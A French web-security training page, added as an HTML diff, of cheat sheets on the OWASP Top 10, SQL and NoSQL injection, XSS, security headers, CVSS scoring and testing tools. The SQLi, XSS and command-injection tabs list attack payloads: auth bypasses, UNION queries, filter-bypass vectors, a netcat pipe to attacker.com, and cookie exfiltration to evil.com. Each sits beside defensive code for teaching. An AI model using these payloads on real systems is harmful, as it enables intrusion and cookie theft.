@@ -1,0 +1,568 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>Ressources & Cheat Sheets | Formation Sécurité Web</title>
+  <link rel="stylesheet" href="../shared.css">
+  <style>
+    .tabs-bar{display:flex;gap:0.3rem;flex-wrap:wrap;margin-bottom:1.5rem;border-bottom:1px solid rgba(255,255,255,0.08);padding-bottom:0.5rem;}
+    .tab-btn{padding:0.5rem 1rem;background:none;border:1px solid transparent;border-radius:8px;color:#8b949e;font-size:0.83rem;font-weight:600;cursor:pointer;transition:all 0.2s;white-space:nowrap;}
+    .tab-btn:hover{color:#e6edf3;border-color:rgba(255,255,255,0.12);}
+    .tab-btn.active{background:rgba(239,68,68,0.12);border-color:rgba(239,68,68,0.35);color:#ef4444;}
+    .tab-panel{display:none;}
+    .tab-panel.active{display:block;animation:fadeIn 0.25s ease;}
+    @keyframes fadeIn{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:none}}
+    .cheat-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(280px,1fr));gap:0.8rem;margin-bottom:1.5rem;}
+    .cheat-card{background:rgba(22,27,34,0.70);border:1px solid rgba(255,255,255,0.08);border-radius:12px;padding:1rem;}
+    .cheat-card h3{font-size:0.82rem;font-weight:700;text-transform:uppercase;letter-spacing:1px;margin-bottom:0.6rem;}
+    .cheat-card ul{list-style:none;display:flex;flex-direction:column;gap:0.3rem;}
+    .cheat-card li{font-size:0.8rem;color:#c9d1d9;display:flex;align-items:flex-start;gap:0.4rem;}
+    .cheat-card li::before{content:'›';color:#ef4444;font-weight:700;flex-shrink:0;}
+    code{background:rgba(255,255,255,0.06);border:1px solid rgba(255,255,255,0.08);border-radius:4px;padding:0.1em 0.35em;font-size:0.85em;font-family:'Cascadia Code','Consolas',monospace;color:#79c0ff;}
+    .severity-tag{display:inline-block;padding:0.1rem 0.45rem;border-radius:10px;font-size:0.7rem;font-weight:700;margin-left:0.4rem;}
+    .sev-c{background:rgba(248,81,73,0.25);color:#f85149;}
+    .sev-h{background:rgba(240,196,25,0.25);color:#f0c419;}
+    .sev-m{background:rgba(121,192,255,0.25);color:#79c0ff;}
+    .sev-l{background:rgba(63,185,80,0.25);color:#3fb950;}
+    .owasp-list{display:flex;flex-direction:column;gap:0.55rem;}
+    .owasp-item{background:rgba(22,27,34,0.70);border:1px solid rgba(255,255,255,0.08);border-radius:10px;padding:0.8rem 1rem;display:flex;align-items:center;gap:0.8rem;}
+    .owasp-num{font-size:0.72rem;font-weight:700;color:#8b949e;width:36px;flex-shrink:0;}
+    .owasp-name{font-weight:600;font-size:0.88rem;}
+    .owasp-desc{font-size:0.76rem;color:#8b949e;margin-top:0.1rem;}
+    .owasp-pill{padding:0.15rem 0.5rem;border-radius:8px;font-size:0.68rem;font-weight:700;flex-shrink:0;margin-left:auto;}
+    .pill-r{background:rgba(248,81,73,0.15);color:#f85149;border:1px solid rgba(248,81,73,0.3);}
+    .pill-o{background:rgba(247,129,102,0.15);color:#f78166;border:1px solid rgba(247,129,102,0.3);}
+    .pill-y{background:rgba(240,196,25,0.15);color:#f0c419;border:1px solid rgba(240,196,25,0.3);}
+    pre.ref{background:rgba(13,17,23,0.80);border:1px solid rgba(255,255,255,0.08);border-radius:10px;padding:1rem 1.2rem;overflow-x:auto;font-size:0.8rem;line-height:1.7;font-family:'Cascadia Code','Consolas',monospace;color:#c9d1d9;margin-bottom:0.8rem;}
+    pre.ref .kw{color:#f0c419;}
+    pre.ref .str{color:#a5d6ff;}
+    pre.ref .cm{color:#484f58;}
+    pre.ref .ok{color:#3fb950;}
+    pre.ref .danger{color:#f85149;}
+    pre.ref .val{color:#d2a8ff;}
+    .cvss-table{width:100%;border-collapse:collapse;font-size:0.8rem;margin-bottom:1rem;}
+    .cvss-table th{background:rgba(239,68,68,0.12);color:#ef4444;padding:0.55rem 0.7rem;text-align:left;font-size:0.72rem;text-transform:uppercase;letter-spacing:1px;}
+    .cvss-table td{padding:0.5rem 0.7rem;border-bottom:1px solid rgba(255,255,255,0.05);}
+    .cvss-table tr:last-child td{border:none;}
+    .tool-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(220px,1fr));gap:0.7rem;}
+    .tool-card{background:rgba(22,27,34,0.70);border:1px solid rgba(255,255,255,0.08);border-radius:10px;padding:0.9rem;}
+    .tool-name{font-weight:700;font-size:0.88rem;margin-bottom:0.2rem;}
+    .tool-type{font-size:0.7rem;color:#8b949e;margin-bottom:0.5rem;text-transform:uppercase;letter-spacing:1px;}
+    .tool-desc{font-size:0.78rem;color:#c9d1d9;}
+    .section-h2{font-size:0.72rem;font-weight:700;letter-spacing:2px;text-transform:uppercase;color:#8b949e;margin:1.5rem 0 0.7rem;}
+  </style>
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">Ressources & Cheat Sheets</span>
+  <a class="back-link" href="../index.html">← Modules</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">Ressources</div>
+    <a href="#" class="nav-link" onclick="switchTab('owasp');return false;">OWASP Top 10</a>
+    <a href="#" class="nav-link" onclick="switchTab('sqli');return false;">SQLi & NoSQL</a>
+    <a href="#" class="nav-link" onclick="switchTab('xss');return false;">XSS</a>
+    <a href="#" class="nav-link" onclick="switchTab('headers');return false;">Security Headers</a>
+    <a href="#" class="nav-link" onclick="switchTab('cvss');return false;">CVSS & Scoring</a>
+    <a href="#" class="nav-link" onclick="switchTab('outils');return false;">Outils</a>
+  </nav>
+  <main class="content">
+    <section class="section">
+      <h1 style="font-size:1.3rem;font-weight:700;margin-bottom:0.3rem">Ressources & Cheat Sheets</h1>
+      <p style="color:#8b949e;font-size:0.85rem;margin-bottom:1.5rem">Références rapides pour la sécurité web — OWASP, payloads, headers, scoring.</p>
+
+      <div class="tabs-bar">
+        <button class="tab-btn active" id="tab-owasp"   onclick="switchTab('owasp')">OWASP Top 10</button>
+        <button class="tab-btn"        id="tab-sqli"    onclick="switchTab('sqli')">SQLi & NoSQL</button>
+        <button class="tab-btn"        id="tab-xss"     onclick="switchTab('xss')">XSS</button>
+        <button class="tab-btn"        id="tab-headers" onclick="switchTab('headers')">Headers</button>
+        <button class="tab-btn"        id="tab-cvss"    onclick="switchTab('cvss')">CVSS</button>
+        <button class="tab-btn"        id="tab-outils"  onclick="switchTab('outils')">Outils</button>
+      </div>
+
+      <!-- ── OWASP Top 10 ── -->
+      <div class="tab-panel active" id="panel-owasp">
+        <div class="section-h2">OWASP Top 10 — 2021</div>
+        <div class="owasp-list">
+          <div class="owasp-item">
+            <div class="owasp-num">A01</div>
+            <div>
+              <div class="owasp-name">Broken Access Control</div>
+              <div class="owasp-desc">IDOR, escalade de privilèges, exposition de ressources non autorisées</div>
+            </div>
+            <span class="owasp-pill pill-r">Critique</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A02</div>
+            <div>
+              <div class="owasp-name">Cryptographic Failures</div>
+              <div class="owasp-desc">MD5/SHA1 pour mots de passe, HTTP clair, clés hardcodées, pas de sel</div>
+            </div>
+            <span class="owasp-pill pill-r">Critique</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A03</div>
+            <div>
+              <div class="owasp-name">Injection</div>
+              <div class="owasp-desc">SQLi, NoSQLi, Command Injection, XSS, XXE, LDAP Injection</div>
+            </div>
+            <span class="owasp-pill pill-r">Critique</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A04</div>
+            <div>
+              <div class="owasp-name">Insecure Design</div>
+              <div class="owasp-desc">Absence de modèle de menace, logique métier non sécurisée, pas de defense in depth</div>
+            </div>
+            <span class="owasp-pill pill-o">Élevé</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A05</div>
+            <div>
+              <div class="owasp-name">Security Misconfiguration</div>
+              <div class="owasp-desc">Headers absents, stack traces exposées, CORS permissif, .git accessible</div>
+            </div>
+            <span class="owasp-pill pill-o">Élevé</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A06</div>
+            <div>
+              <div class="owasp-name">Vulnerable & Outdated Components</div>
+              <div class="owasp-desc">Dépendances non mises à jour, CVE connues non patchées</div>
+            </div>
+            <span class="owasp-pill pill-o">Élevé</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A07</div>
+            <div>
+              <div class="owasp-name">Identification & Auth Failures</div>
+              <div class="owasp-desc">Brute force, credential stuffing, session fixation, mots de passe faibles</div>
+            </div>
+            <span class="owasp-pill pill-o">Élevé</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A08</div>
+            <div>
+              <div class="owasp-name">Software & Data Integrity Failures</div>
+              <div class="owasp-desc">Dépendances sans vérification d'intégrité, CI/CD non sécurisé, supply chain</div>
+            </div>
+            <span class="owasp-pill pill-y">Moyen</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A09</div>
+            <div>
+              <div class="owasp-name">Security Logging & Monitoring Failures</div>
+              <div class="owasp-desc">Absence de logs, alertes non configurées, intrusions non détectées</div>
+            </div>
+            <span class="owasp-pill pill-y">Moyen</span>
+          </div>
+          <div class="owasp-item">
+            <div class="owasp-num">A10</div>
+            <div>
+              <div class="owasp-name">Server-Side Request Forgery (SSRF)</div>
+              <div class="owasp-desc">Accès aux métadonnées cloud (169.254.169.254), services internes, rebind DNS</div>
+            </div>
+            <span class="owasp-pill pill-o">Élevé</span>
+          </div>
+        </div>
+      </div>
+
+      <!-- ── SQLi ── -->
+      <div class="tab-panel" id="panel-sqli">
+        <div class="section-h2">Patterns SQLi courants</div>
+        <pre class="ref"><span class="cm">-- Auth bypass classique</span>
+<span class="danger">admin'--</span>
+<span class="danger">' OR '1'='1</span>
+<span class="danger">' OR 1=1--</span>
+<span class="danger">admin'/*</span>
+
+<span class="cm">-- UNION SELECT (nb colonnes inconnu)</span>
+<span class="danger">' UNION SELECT NULL--</span>
+<span class="danger">' UNION SELECT NULL,NULL--</span>
+<span class="danger">' UNION SELECT NULL,NULL,NULL--</span>
+<span class="danger">' UNION SELECT username,password,NULL FROM users--</span>
+
+<span class="cm">-- Time-based blind (MySQL)</span>
+<span class="danger">' AND SLEEP(5)--</span>
+<span class="cm">-- Time-based blind (PostgreSQL)</span>
+<span class="danger">'; SELECT pg_sleep(5)--</span>
+<span class="cm">-- Boolean-based blind</span>
+<span class="danger">' AND 1=1--   (vrai)</span>
+<span class="danger">' AND 1=2--   (faux)</span>
+
+<span class="cm">-- Information schema</span>
+<span class="danger">' UNION SELECT table_name,NULL FROM information_schema.tables--</span></pre>
+
+        <div class="section-h2">Prévention SQLi</div>
+        <pre class="ref"><span class="cm">// ✅ node-postgres — paramètres positionnels</span>
+<span class="ok">await db.query('SELECT * FROM users WHERE id = $1', [userId]);</span>
+
+<span class="cm">// ✅ Sequelize ORM</span>
+<span class="ok">User.findOne({ where: { email: req.body.email } });</span>
+
+<span class="cm">// ✅ mysql2 — paramètre ?</span>
+<span class="ok">db.execute('SELECT * FROM users WHERE email = ?', [email]);</span>
+
+<span class="cm">// ❌ Concaténation directe</span>
+<span class="danger">db.query('SELECT * FROM users WHERE id = ' + req.params.id);</span></pre>
+
+        <div class="section-h2">NoSQL Injection (MongoDB)</div>
+        <pre class="ref"><span class="cm">// ❌ Vulnérable — opérateur $gt contourne l'auth</span>
+<span class="danger">POST /login  {"email": {"$gt": ""}, "password": {"$gt": ""}}</span>
+
+<span class="cm">// ✅ Prévention avec mongo-sanitize</span>
+<span class="ok">const sanitize = require('express-mongo-sanitize');
+app.use(sanitize()); // Strip $ et . des entrées</span>
+
+<span class="cm">// ✅ Validation Zod (string stricte)</span>
+<span class="ok">const schema = z.object({ email: z.string().email(), password: z.string().min(1) });
+const { email, password } = schema.parse(req.body);</span></pre>
+
+        <div class="section-h2">Command Injection</div>
+        <pre class="ref"><span class="cm">// Caractères dangereux</span>
+<span class="danger">; && || | $() ` \n</span>
+
+<span class="cm">// Exemples de payloads</span>
+<span class="danger">8.8.8.8; cat /etc/passwd</span>
+<span class="danger">8.8.8.8 && id</span>
+<span class="danger">8.8.8.8 | nc attacker.com 4444</span>
+
+<span class="cm">// ✅ Prévention Node.js — éviter exec(), utiliser spawn() + whitelist</span>
+<span class="ok">const { spawn } = require('child_process');
+const ip = req.body.ip;
+if(!/^(\d{1,3}\.){3}\d{1,3}$/.test(ip)) return res.status(400).end();
+spawn('ping', ['-c', '1', ip]); // Pas de shell, pas d'injection</span></pre>
+      </div>
+
+      <!-- ── XSS ── -->
+      <div class="tab-panel" id="panel-xss">
+        <div class="section-h2">Vecteurs XSS courants</div>
+        <div class="cheat-grid">
+          <div class="cheat-card">
+            <h3 style="color:#f85149">Basiques</h3>
+            <ul>
+              <li><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></li>
+              <li><code>&lt;img src=x onerror=alert(1)&gt;</code></li>
+              <li><code>&lt;svg onload=alert(1)&gt;</code></li>
+              <li><code>&lt;body onload=alert(1)&gt;</code></li>
+              <li><code>&lt;iframe src="javascript:alert(1)"&gt;</code></li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#f0c419">Bypass filtre</h3>
+            <ul>
+              <li><code>&lt;SCRIPT&gt;alert(1)&lt;/SCRIPT&gt;</code> — casse</li>
+              <li><code>&lt;scr&lt;script&gt;ipt&gt;alert(1)</code> — double</li>
+              <li><code>&#60;script&#62;</code> — entités HTML</li>
+              <li><code>&lt;img src=x oNerRoR=alert(1)&gt;</code></li>
+              <li><code>javascript:alert(1)</code> — href / src</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#79c0ff">Vol de cookies</h3>
+            <ul>
+              <li><code>document.cookie</code> → exfiltration</li>
+              <li><code>fetch('//evil.com/?c='+btoa(document.cookie))</code></li>
+              <li><code>new Image().src='//evil.com/'+document.cookie</code></li>
+              <li>Protection : <code>HttpOnly</code> bloque JS</li>
+              <li>Protection : <code>Secure</code> → HTTPS seulement</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#3fb950">Défenses</h3>
+            <ul>
+              <li>Toujours <code>textContent</code> vs <code>innerHTML</code></li>
+              <li>DOMPurify.sanitize() si HTML requis</li>
+              <li>CSP <code>script-src 'nonce-...'</code></li>
+              <li>Encodage contextuel (HTML, JS, URL, CSS)</li>
+              <li>X-XSS-Protection: 0 (désactive bogue IE)</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="section-h2">CSP — niveaux de protection</div>
+        <pre class="ref"><span class="cm">// ❌ Pas de CSP — tout est autorisé</span>
+<span class="danger">Aucun header Content-Security-Policy</span>
+
+<span class="cm">// ⚠️  CSP basique — bloque inline et CDN inconnus</span>
+Content-Security-Policy: <span class="str">script-src 'self'</span>
+
+<span class="cm">// ✅ CSP avec nonce — seuls les scripts signés s'exécutent</span>
+Content-Security-Policy: <span class="ok">script-src 'nonce-abc123'</span>
+<span class="cm">// HTML : &lt;script nonce="abc123"&gt;...&lt;/script&gt;</span>
+
+<span class="cm">// ✅ Strict CSP (recommandé)</span>
+Content-Security-Policy: <span class="ok">default-src 'none'; script-src 'nonce-{random}' 'strict-dynamic';
+  style-src 'self'; img-src 'self' data:; font-src 'self' https://fonts.gstatic.com;
+  connect-src 'self'; frame-ancestors 'none'</span></pre>
+      </div>
+
+      <!-- ── Headers ── -->
+      <div class="tab-panel" id="panel-headers">
+        <div class="section-h2">Headers de sécurité essentiels</div>
+        <div class="cheat-grid">
+          <div class="cheat-card">
+            <h3 style="color:#ef4444">HSTS</h3>
+            <ul>
+              <li><code>Strict-Transport-Security</code></li>
+              <li><code>max-age=63072000</code> (2 ans)</li>
+              <li><code>includeSubDomains</code></li>
+              <li><code>preload</code> — liste navigateurs</li>
+              <li>Force HTTPS même après redirection</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#79c0ff">Anti-clickjacking</h3>
+            <ul>
+              <li><code>X-Frame-Options: DENY</code></li>
+              <li>ou <code>SAMEORIGIN</code></li>
+              <li>CSP <code>frame-ancestors 'none'</code></li>
+              <li>Empêche iframes malveillantes</li>
+              <li>Prévention UI Redressing</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#f0c419">MIME Sniffing</h3>
+            <ul>
+              <li><code>X-Content-Type-Options: nosniff</code></li>
+              <li>Empêche interprétation erronée</li>
+              <li>Bloque MIME confusion attacks</li>
+              <li>Obligatoire si upload de fichiers</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#3fb950">Referrer</h3>
+            <ul>
+              <li><code>Referrer-Policy: strict-origin-when-cross-origin</code></li>
+              <li>Protège les URLs sensibles</li>
+              <li><code>no-referrer</code> = plus restrictif</li>
+              <li>Évite fuite de tokens dans l'URL</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#d2a8ff">Permissions</h3>
+            <ul>
+              <li><code>Permissions-Policy: camera=(), microphone=()</code></li>
+              <li>Désactive APIs navigateur inutiles</li>
+              <li><code>geolocation=(self)</code></li>
+              <li>Réduit la surface d'attaque</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#f78166">CORS sécurisé</h3>
+            <ul>
+              <li>Ne jamais <code>Access-Control-Allow-Origin: *</code> avec credentials</li>
+              <li>Whitelist des origines autorisées</li>
+              <li><code>Access-Control-Allow-Credentials: true</code> = origine explicite</li>
+              <li>Valider <code>Origin</code> côté serveur</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="section-h2">Configuration Helmet.js complète</div>
+        <pre class="ref"><span class="kw">const</span> helmet = require(<span class="str">'helmet'</span>);
+app.use(helmet({
+  <span class="ok">contentSecurityPolicy</span>: {
+    directives: {
+      defaultSrc: [<span class="str">"'none'"</span>],
+      scriptSrc:  [<span class="str">"'self'"</span>, (req,res)=>`'nonce-${res.locals.nonce}'`],
+      styleSrc:   [<span class="str">"'self'"</span>],
+      imgSrc:     [<span class="str">"'self'"</span>, <span class="str">'data:'</span>],
+      connectSrc: [<span class="str">"'self'"</span>],
+      frameAncestors: [<span class="str">"'none'"</span>],
+    }
+  },
+  <span class="ok">hsts</span>: { maxAge: 63072000, includeSubDomains: true, preload: true },
+  <span class="ok">frameguard</span>: { action: <span class="str">'deny'</span> },
+  <span class="ok">noSniff</span>: true,
+  <span class="ok">referrerPolicy</span>: { policy: <span class="str">'strict-origin-when-cross-origin'</span> },
+  <span class="ok">permissionsPolicy</span>: { features: { camera: [<span class="str">"'none'"</span>], microphone: [<span class="str">"'none'"</span>] } },
+}));</pre>
+      </div>
+
+      <!-- ── CVSS ── -->
+      <div class="tab-panel" id="panel-cvss">
+        <div class="section-h2">CVSS v3.1 — Score de sévérité</div>
+        <table class="cvss-table">
+          <thead><tr><th>Score</th><th>Sévérité</th><th>Action recommandée</th><th>Exemples</th></tr></thead>
+          <tbody>
+            <tr><td><span class="severity-tag sev-c">9.0 – 10.0</span></td><td style="color:#f85149;font-weight:700">Critique</td><td>Patch immédiat (< 24h)</td><td>Log4Shell, EternalBlue</td></tr>
+            <tr><td><span class="severity-tag sev-h">7.0 – 8.9</span></td><td style="color:#f0c419;font-weight:700">Élevé</td><td>Patch rapide (< 7j)</td><td>SQLi non authentifié</td></tr>
+            <tr><td><span class="severity-tag sev-m">4.0 – 6.9</span></td><td style="color:#79c0ff;font-weight:700">Moyen</td><td>Planifier (< 30j)</td><td>XSS réfléchi, IDOR</td></tr>
+            <tr><td><span class="severity-tag sev-l">0.1 – 3.9</span></td><td style="color:#3fb950;font-weight:700">Bas</td><td>Backlog</td><td>Verbose errors</td></tr>
+          </tbody>
+        </table>
+
+        <div class="section-h2">Métriques de base CVSS v3.1</div>
+        <div class="cheat-grid">
+          <div class="cheat-card">
+            <h3 style="color:#ef4444">Vecteur d'attaque (AV)</h3>
+            <ul>
+              <li><strong>N</strong> — Network : via réseau (pire)</li>
+              <li><strong>A</strong> — Adjacent : réseau local</li>
+              <li><strong>L</strong> — Local : accès machine</li>
+              <li><strong>P</strong> — Physical : accès physique</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#79c0ff">Complexité & Privilèges</h3>
+            <ul>
+              <li><strong>AC:L</strong> — Low : reproductible facilement</li>
+              <li><strong>AC:H</strong> — High : conditions précises</li>
+              <li><strong>PR:N</strong> — None : sans auth</li>
+              <li><strong>PR:L/H</strong> — Low/High : avec auth</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#f0c419">Impact (CIA)</h3>
+            <ul>
+              <li><strong>C</strong> onfidentiality : fuite de données</li>
+              <li><strong>I</strong> ntegrity : modification de données</li>
+              <li><strong>A</strong> vailability : DoS, disruption</li>
+              <li>Chaque : None / Low / High</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#3fb950">Scope</h3>
+            <ul>
+              <li><strong>S:U</strong> — Unchanged : impact limité</li>
+              <li><strong>S:C</strong> — Changed : pivotage possible</li>
+              <li>Exemple : SSRF → S:C si accès au cloud</li>
+              <li>Augmente significativement le score</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="section-h2">Exemple — Log4Shell (CVE-2021-44228)</div>
+        <pre class="ref">CVSS:3.1/AV:<span class="danger">N</span>/AC:<span class="danger">L</span>/PR:<span class="danger">N</span>/UI:<span class="danger">N</span>/S:<span class="danger">C</span>/C:<span class="danger">H</span>/I:<span class="danger">H</span>/A:<span class="danger">H</span>
+Score : <span class="danger">10.0 CRITIQUE</span>
+
+AV:N  → exploitable via Internet
+AC:L  → très simple à exploiter
+PR:N  → aucune authentification requise
+UI:N  → aucune interaction utilisateur
+S:C   → scope changé — RCE possible
+C/I/A:H → confidentialité, intégrité, disponibilité totalement compromises</pre>
+      </div>
+
+      <!-- ── Outils ── -->
+      <div class="tab-panel" id="panel-outils">
+        <div class="section-h2">Outils d'analyse & test</div>
+        <div class="tool-grid">
+          <div class="tool-card">
+            <div class="tool-name">OWASP ZAP</div>
+            <div class="tool-type">Scan actif / passif</div>
+            <div class="tool-desc">Proxy interceptant + scanner automatique de vulnérabilités web. Gratuit, open-source.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">Burp Suite</div>
+            <div class="tool-type">Proxy / Fuzzing</div>
+            <div class="tool-desc">Standard industrie pour tests de pénétration web. Intruder, Repeater, Scanner (Community limitée).</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">sqlmap</div>
+            <div class="tool-type">SQLi automatisé</div>
+            <div class="tool-desc">Détection et exploitation automatique d'injections SQL. Supporte 30+ bases de données.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">nikto</div>
+            <div class="tool-type">Scanner web</div>
+            <div class="tool-desc">Scan de serveurs web — fichiers dangereux, versions, configurations par défaut.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">nmap</div>
+            <div class="tool-type">Scan réseau</div>
+            <div class="tool-desc">Découverte réseau, ports ouverts, versions de services, scripts NSE de sécurité.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">Metasploit</div>
+            <div class="tool-type">Exploitation</div>
+            <div class="tool-desc">Framework d'exploitation avec modules pour CVE connues. Usage tests autorisés uniquement.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">trufflehog / gitleaks</div>
+            <div class="tool-type">Secrets dans le code</div>
+            <div class="tool-desc">Scan de dépôts git pour secrets hardcodés — clés API, passwords, tokens.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">npm audit / snyk</div>
+            <div class="tool-type">Dépendances</div>
+            <div class="tool-desc">Détecte les vulnérabilités dans les dépendances npm. Snyk propose la remédiation automatique.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">Semgrep</div>
+            <div class="tool-type">SAST</div>
+            <div class="tool-desc">Analyse statique du code source — règles de sécurité pour JS, Python, Go, Java.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">SSL Labs</div>
+            <div class="tool-type">TLS / HTTPS</div>
+            <div class="tool-desc">Analyse la configuration TLS d'un serveur — protocoles, ciphers, certificat, HSTS.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">securityheaders.com</div>
+            <div class="tool-type">Headers HTTP</div>
+            <div class="tool-desc">Analyse les headers de sécurité d'une URL — note A+ à F avec recommandations.</div>
+          </div>
+          <div class="tool-card">
+            <div class="tool-name">Have I Been Pwned</div>
+            <div class="tool-type">Credential check</div>
+            <div class="tool-desc">Vérifie si un email ou mot de passe a été compromis dans une fuite. API k-anonymity.</div>
+          </div>
+        </div>
+
+        <div class="section-h2">Plateformes d'entraînement</div>
+        <div class="cheat-grid">
+          <div class="cheat-card">
+            <h3 style="color:#ef4444">Labs vulnérables</h3>
+            <ul>
+              <li>DVWA (Damn Vulnerable Web App)</li>
+              <li>WebGoat (OWASP)</li>
+              <li>Juice Shop (OWASP)</li>
+              <li>HackTheBox — machines web</li>
+              <li>TryHackMe — parcours guidés</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#79c0ff">Références officielles</h3>
+            <ul>
+              <li>owasp.org — guides, checklists</li>
+              <li>cve.mitre.org — base CVE</li>
+              <li>nvd.nist.gov — CVSS scores</li>
+              <li>cheatsheetseries.owasp.org</li>
+              <li>portswigger.net/web-security</li>
+            </ul>
+          </div>
+          <div class="cheat-card">
+            <h3 style="color:#3fb950">Certifications</h3>
+            <ul>
+              <li>eWPT (eLearnSecurity)</li>
+              <li>CEH (EC-Council)</li>
+              <li>OSCP (Offensive Security)</li>
+              <li>CompTIA Security+</li>
+              <li>GWAPT (GIAC)</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+
+    </section>
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · Ressources & Cheat Sheets</footer>
+<script src="../shared.js" defer></script>
+<script>
+  function switchTab(id){
+    document.querySelectorAll('.tab-btn').forEach(b=>b.classList.remove('active'));
+    document.querySelectorAll('.tab-panel').forEach(p=>p.classList.remove('active'));
+    document.getElementById('tab-'+id).classList.add('active');
+    document.getElementById('panel-'+id).classList.add('active');
+  }
+</script>
+</body>
+</html>
